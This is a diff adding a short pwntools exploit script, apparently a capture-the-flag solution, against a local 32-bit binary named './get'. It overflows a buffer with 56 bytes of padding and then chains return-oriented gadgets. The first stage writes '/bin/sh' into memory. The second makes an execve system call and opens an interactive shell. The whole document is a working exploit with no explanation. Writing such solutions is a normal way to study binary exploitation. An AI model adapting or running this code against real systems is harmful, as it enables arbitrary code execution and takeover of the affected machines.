@@ -1,0 +1,18 @@
+from pwn import*
+p=process('./get')
+p1=b"A"*56+p32(0x0804f630) + p32(0x08048a20) + p32(0x080ec080)
+p2  = b"A" * 56
+p2 += p32(0x0806fc30)
+p2 += p32(0)
+p2 += p32(0)
+p2 += p32(0x080ec080)
+p2 += p32(0x080b91e6)
+p2 += p32(11)
+p2 += p32(0x0806d7e5)
+p.sendline(p1)
+time.sleep(0.2)
+p.sendline(b"/bin/sh")
+time.sleep(0.2)
+p.sendline(p2)
+time.sleep(0.5)
+p.interactive()
